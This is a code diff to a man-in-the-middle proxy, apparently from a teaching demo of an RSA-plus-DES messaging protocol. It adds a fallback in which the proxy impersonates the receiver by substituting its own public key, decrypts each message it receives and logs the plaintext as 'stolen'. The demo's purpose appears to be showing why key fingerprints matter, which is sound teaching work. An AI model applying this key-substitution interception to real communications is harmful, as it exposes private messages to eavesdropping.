@@ -145,12 +145,16 @@ class MitmProxy:
     def _bridge(self, client):
         """client = the sender. Open a connection to the real receiver and
         shuttle frames between them, applying the chosen attack mode."""
+        self.on_observe("recv->send", b"", "A sender connected to the attacker.")
         upstream = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
         try:
             upstream.connect((self.receiver_host, self.receiver_port))
         except OSError as e:
-            self.on_observe("error", b"", f"cannot reach receiver: {e}")
-            client.close()
+            # Can't reach the real receiver -> still READ the sender's messages
+            # by impersonating the receiver (the sender is pointed at us anyway).
+            self.on_observe("error", b"", f"cannot reach the real receiver ({e}); "
+                            "reading the messages here instead.")
+            self._fake_receiver(client)
             return
 
         keysub = self.mode == KEYSUB  # decided once, at handshake time
@@ -305,6 +309,45 @@ class MitmProxy:
                             f"INJECTED my own voice (seq={seq}), "
                             f"{len(payload):,} bytes")
         return True
+
+    def _fake_receiver(self, client):
+        """Read-only fallback: the attacker pretends to BE the receiver, so it
+        reads every message the sender sends (the sender encrypted the DES key
+        with our key, so we can decrypt). Used when the real receiver can't be
+        reached - the attacker still shows the secret messages."""
+        self._ensure_fake_keys()
+        try:
+            # Handshake: send our key (as if we were the receiver), read theirs.
+            client.sendall(self._pem_frame(self._fake_recv_pub))
+            self._recv_frame_raw(client)                       # sender's public key
+            self.on_observe("attack", b"", "Impersonating the receiver - the sender "
+                            "is talking to the attacker and will NOT notice unless it "
+                            "checks the key fingerprint.")
+            msg_index = 0
+            while self._running:
+                frame = self._recv_frame_raw(client)
+                msg_index += 1
+                parsed = secure_message.parse_message(frame[4:])
+                header = parsed["header"]
+                body_start = body_offset(frame)
+                self.on_observe("send->recv", frame,
+                                f"data msg #{msg_index}, {len(frame)} bytes. Ciphertext: "
+                                f"{_hex_preview(frame[body_start + 8:])}")
+                des_key = rsa_keyexchange.decrypt_des_key(parsed["enc_key"],
+                                                          self._fake_recv_priv)
+                payload = des_cipher.decrypt_cbc(parsed["body"], des_key)
+                if header.get("kind") == secure_message.KIND_TEXT:
+                    self.on_observe("stolen", payload,
+                                    "READ the message: "
+                                    + repr(payload.decode("utf-8", "replace")))
+                else:
+                    self.on_observe("stolen", payload,
+                                    f"READ a {header.get('kind')} message, "
+                                    f"{len(payload):,} bytes (press Play real voice).")
+        except (ConnectionError, OSError, ValueError, struct.error, IndexError):
+            pass
+        finally:
+            client.close()
 
     def _pass_through(self, src, dst, label):
         try:
